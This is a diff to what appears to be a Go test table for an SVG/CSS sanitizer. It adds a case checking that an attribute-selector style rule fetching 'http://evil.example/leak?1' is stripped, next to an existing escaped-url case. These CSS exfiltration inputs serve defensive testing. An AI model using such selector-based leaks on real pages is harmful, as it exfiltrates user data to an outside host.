@@ -76,6 +76,12 @@ var unfoldableCases = []struct {
 		[]string{"declaration fill: external reference"},
 	},
 	{
+		"an attribute selector that would leak a value",
+		`<style>rect[width^="1"]{fill:url(http://evil.example/leak?1)}</style><rect width="1"/>`,
+		`<rect width="1"/>`,
+		[]string{"declaration fill: external reference", `rule rect[width^="1"]: unsupported style`},
+	},
+	{
 		"an escape is not decoded",
 		`<rect style="fill:u\72l(http://evil.example/)"/>`,
 		`<rect/>`,
